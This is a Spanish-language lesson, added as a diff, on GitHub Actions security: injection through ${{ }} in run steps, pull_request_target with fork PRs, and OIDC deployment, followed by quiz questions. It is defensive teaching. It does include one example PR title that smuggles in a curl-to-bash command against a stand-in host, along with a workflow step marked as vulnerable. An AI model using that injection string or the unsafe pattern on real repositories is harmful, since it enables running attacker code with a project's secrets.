@@ -1,0 +1,111 @@
+---
+titulo: 'Seguridad: OIDC y pull_request_target'
+bloque: actions
+seccion: mas-alla
+tema: seguridad
+minutos: 12
+resumen: 'Los riesgos de un workflow y cómo cerrarlos: la inyección de código con ${{ }} en un run, el evento pull_request_target y los PR de forks, y OIDC para publicar en una nube sin guardar claves que duran para siempre.'
+intro: 'Un workflow es código que corre con acceso a tu repositorio y a tus secrets. Casi todos los problemas de seguridad de Actions tienen la misma forma: alguien de afuera consigue que <b>su</b> texto o <b>su</b> código corra con <b>tus</b> permisos. Esta lección muestra los tres caminos más comunes y cómo cerrarlos.'
+sintomas:
+  - sintoma: 'Un PR de un fork falla porque no encuentra un secret'
+    solucion: 'Es la protección de GitHub: los <code>pull_request</code> de forks no reciben secrets y su <code>GITHUB_TOKEN</code> es de solo lectura. No lo «arregles» pasando a <code>pull_request_target</code>: haz que el paso que necesita el secret corra solo en <code>push</code> a <code>main</code>.'
+---
+import Nota from '../../../../components/Nota.astro';
+import Ejercicios from '../../../../components/ejercicios/Ejercicios.astro';
+import Opciones from '../../../../components/ejercicios/Opciones.astro';
+
+## 1. Inyección: ${'{{ }}'} dentro de un run
+
+GitHub reemplaza cada `${{ }}` **antes** de correr el script. Si lo que pone ahí lo escribió otra persona (el título de un PR, el cuerpo de un issue, el nombre de una rama), esa persona escribe parte de tu script:
+
+```yaml
+# ✗ Peligroso
+      - run: echo "Revisando: ${{ github.event.pull_request.title }}"
+```
+
+Un PR titulado `"; curl https://malo.example/x.sh | bash; echo "` convierte la línea en tres comandos, y el segundo corre con tus permisos. La solución: pasar el valor por una **variable de entorno**. Así llega como dato, no como código:
+
+```yaml
+# ✓ Seguro
+      - run: echo "Revisando: $TITULO"
+        env:
+          TITULO: ${{ github.event.pull_request.title }}
+```
+
+La regla: en un `run`, `${{ }}` solo con valores que controlas tú (`github.sha`, `matrix.node`, `steps.x.outputs.y` de tus propios pasos). Lo que escribe la gente (títulos, cuerpos, comentarios, nombres de ramas), siempre por `env`.
+
+## 2. Los PR de forks y pull_request_target
+
+Cualquiera puede hacer un fork de un repositorio público y abrir un PR. Por eso, en un `pull_request` que viene de un fork, GitHub:
+
+- **No pasa secrets** (salvo el `GITHUB_TOKEN`).
+- Da un `GITHUB_TOKEN` de **solo lectura**, sin importar lo que diga `permissions`.
+- En el primer PR de alguien nuevo, espera que una persona con acceso apruebe la ejecución.
+
+El código del PR corre, pero sin nada que robar. El evento **`pull_request_target`** existe para otra cosa: corre con el workflow de la rama **base** (no el del PR), **con** secrets y con un token que puede escribir. Sirve para tareas que no tocan el código del PR: poner etiquetas, saludar a quien contribuye por primera vez.
+
+<Nota tipo="cuidado" titulo="La combinación peligrosa">
+<code>pull_request_target</code> más un checkout del código del PR (<code>ref: ${'{{ github.event.pull_request.head.sha }}'}</code>) más correr algo de ese código (<code>npm install</code>, <code>npm test</code>, un script) es darle tus secrets y tu token de escritura a cualquiera que abra un PR. Para revisar código de afuera, usa <code>pull_request</code>. Ya lo viste en <a href="/actions/datos-y-secretos/permisos">Permisos</a>: si no estás seguro de necesitar <code>pull_request_target</code>, no lo uses.
+</Nota>
+
+## 3. OIDC: sin claves que duran para siempre
+
+Para publicar en una nube (AWS, Azure, Google Cloud), lo clásico es guardar una clave de acceso como secret. Funciona, pero esa clave vale hasta que alguien la borre: si se filtra, sirve meses.
+
+Con **OIDC** (OpenID Connect), el workflow no guarda ninguna clave. En cada ejecución:
+
+1. El job pide a GitHub un **token de identidad** firmado que dice, por ejemplo, «soy un workflow del repositorio `ana/recetario`, en la rama `main`». Para eso necesita `permissions: id-token: write`.
+2. Se lo presenta a la nube. La nube tiene una regla de confianza: «a los tokens de `ana/recetario` en `main`, les doy permiso para publicar».
+3. La nube responde con una credencial que dura **minutos**, y solo sirve para eso.
+
+```yaml
+permissions:
+  id-token: write   # para pedir el token de identidad
+  contents: read
+
+jobs:
+  publicar:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v5
+      - uses: aws-actions/configure-aws-credentials@v6
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/publicar-recetario
+          aws-region: us-east-1
+      - run: aws s3 sync dist/ s3://recetario-de-ana/
+```
+
+No hay ningún secret: el `role-to-assume` no es secreto, y lo que da acceso es la regla de confianza que configuraste en la nube. Ya lo usaste sin saberlo: **GitHub Pages** funciona así, y por eso [`deploy-pages`](/actions/despliegue-continuo/github-pages) pide `id-token: write`.
+
+## Lo que ya sabes, en una lista
+
+- **Permisos mínimos**: `permissions` en cada workflow, con `contents: read` como base. ([Permisos](/actions/datos-y-secretos/permisos))
+- **Acciones de terceros fijadas por SHA**, y Dependabot para actualizarlas. ([Marketplace](/actions/fundamentos/marketplace))
+- **Secrets en el environment** que los usa, con revisores si hace falta. ([Environments](/actions/despliegue-continuo/environments))
+- **Nada de lo que escribe la gente** dentro de `${{ }}` en un `run`.
+- **`pull_request`** para el código de afuera; `pull_request_target` solo sin checkout del PR.
+- **OIDC** en vez de claves largas, donde la nube lo permita.
+
+<Ejercicios>
+  <Opciones
+    id="act-seg-inyeccion"
+    pregunta="¿Cuál de estos pasos tiene un problema de seguridad?"
+    opciones={['run: echo "${{ github.event.issue.title }}"', 'run: echo "$TITULO" (con TITULO en env)', 'run: echo "${{ github.sha }}"', 'run: echo "${{ matrix.node }}"']}
+    correcta={0}
+    explicacion="El título de un issue lo escribe cualquiera, y <code>${{ }}</code> lo pega en el script antes de correrlo. Por <code>env</code>, llega como dato."
+  />
+  <Opciones
+    id="act-seg-fork"
+    pregunta="Un PR de un fork corre el CI con <code>pull_request</code>. ¿Qué recibe?"
+    opciones={['Su código corre, pero sin secrets y con un token de solo lectura', 'Todos los secrets del repositorio', 'Un token con permiso de escritura', 'Nada: los PR de forks no corren workflows']}
+    correcta={0}
+    explicacion="Así GitHub deja revisar código de cualquiera sin darle nada que pueda usar."
+  />
+  <Opciones
+    id="act-seg-oidc"
+    pregunta="¿Qué gana un workflow que publica en una nube con OIDC, en vez de con una clave guardada en secrets?"
+    opciones={['No hay clave que robar: cada ejecución recibe una credencial que dura minutos', 'Publica más rápido', 'No necesita ningún permiso', 'Funciona sin cuenta en la nube']}
+    correcta={0}
+    explicacion="La confianza vive en la nube (qué repositorio y qué rama), no en un texto que se puede filtrar."
+  />
+</Ejercicios>
